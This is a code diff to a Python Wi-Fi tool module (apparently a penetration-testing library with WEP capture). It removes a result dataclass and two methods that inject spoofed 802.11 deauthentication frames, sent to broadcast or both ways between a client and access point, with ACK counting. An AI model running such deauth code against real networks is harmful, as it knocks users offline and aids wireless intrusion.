@@ -3,7 +3,6 @@ chipset driver. The 802.11 state (AP/client registry, WEP capture, packet stats)
 ``WlanSink``, owned by the ``WlanArray`` this interface is pooled into."""
 import asyncio
 import logging
-from dataclasses import dataclass
 from typing import List, Optional, Callable, Any
 
 import usb.core
@@ -15,28 +14,9 @@ from wifit3.errors import (
 )
 from wifit3.wlan.channels import scan_hop_order
 from wifit3.dot11.packet import Packet
-from wifit3.dot11.deauth import build_deauth, deauth_nav_bytes
 from wifit3.dot11.mac import str_to_mac, mac_to_str, random_client_mac
 
 logger = logging.getLogger(__name__)
-
-
-@dataclass
-class DeauthResult:
-    """Per-direction TX-ACK tally for a client-directed de-auth (see ``deauth_client``)."""
-    client_acks: int = 0
-    client_sent: int = 0
-    ap_acks: int = 0
-    ap_sent: int = 0
-    measured: bool = False
-
-    @property
-    def total_acked(self) -> int:
-        return self.client_acks + self.ap_acks
-
-    @property
-    def total_sent(self) -> int:
-        return self.client_sent + self.ap_sent
 
 
 class WlanInterface:
@@ -240,56 +220,6 @@ class WlanInterface:
     def supported_channels(self) -> List[int]:
         """Channels the active driver can tune to (delegates to the driver)."""
         return self.driver.SUPPORTED_CHANNELS
-
-    def _deauth_frame(self, dest: bytes, src: bytes, ap_mac: bytes, dest_str: str) -> bytes:
-        """One 802.11 deauth MPDU addressed dest←src, reason 7, destination-keyed ACK NAV."""
-        return build_deauth(dest, src, ap_mac, 7, duration=deauth_nav_bytes(dest_str))
-
-    async def deauth_broadcast(self, ap_bssid: str, count: int = 20) -> int:
-        """Spray AP→broadcast de-auth frames. The caller has this card tuned to the AP's channel."""
-        ap_bssid = ap_bssid.lower()
-        ap_mac = str_to_mac(ap_bssid)
-        bcast = b"\xff\xff\xff\xff\xff\xff"
-        frame = self._deauth_frame(bcast, ap_mac, ap_mac, "ff:ff:ff:ff:ff:ff")
-        logger.info("Injecting broadcast de-auth (%dx) on CH %d from %s",
-                    count, self.current_channel, ap_bssid)
-        for _ in range(count):
-            await self.send_no_wait(frame)
-            await asyncio.sleep(0.01)
-        return count
-
-    async def deauth_client(self, ap_bssid: str, client_bssid: str,
-                            rounds: int = 10) -> DeauthResult:
-        """De-auth one client both ways, tallying how many frames each endpoint ACKed.
-
-        AP->Client frames are ACKed by the CLIENT (the ACK's RA is the AP MAC we spoofed as
-        sender); Client->AP frames are ACKed by the AP (RA = the client MAC we spoofed)."""
-        ap_bssid = ap_bssid.lower()
-        client_bssid = client_bssid.lower()
-        ap_mac = str_to_mac(ap_bssid)
-        cl_mac = str_to_mac(client_bssid)
-        client_deauth = self._deauth_frame(cl_mac, ap_mac, ap_mac, client_bssid)   # AP→Client
-        ap_deauth = self._deauth_frame(ap_mac, cl_mac, ap_mac, ap_bssid)           # Client→AP
-        logger.info("Injecting client de-auth (%dx pairs) on CH %d: %s <-> %s",
-                    rounds, self.current_channel, ap_bssid, client_bssid)
-
-        driver = self.driver
-        res = DeauthResult(measured=True)
-        await driver.enable_rx_acks()
-        try:
-            for _ in range(rounds):
-                landed_c = await self.send_until_ack(client_deauth)
-                res.client_sent += 1
-                if landed_c:
-                    res.client_acks += 1
-                landed_a = await self.send_until_ack(ap_deauth)
-                res.ap_sent += 1
-                if landed_a:
-                    res.ap_acks += 1
-                await asyncio.sleep(0.01)
-        finally:
-            await driver.disable_rx_acks()
-        return res
 
     async def start_hopping(self, channels: List[int] = None, interval: float = 0.5):
         """Spawn the hop task across ``channels``. Called again while already hopping, it replaces the
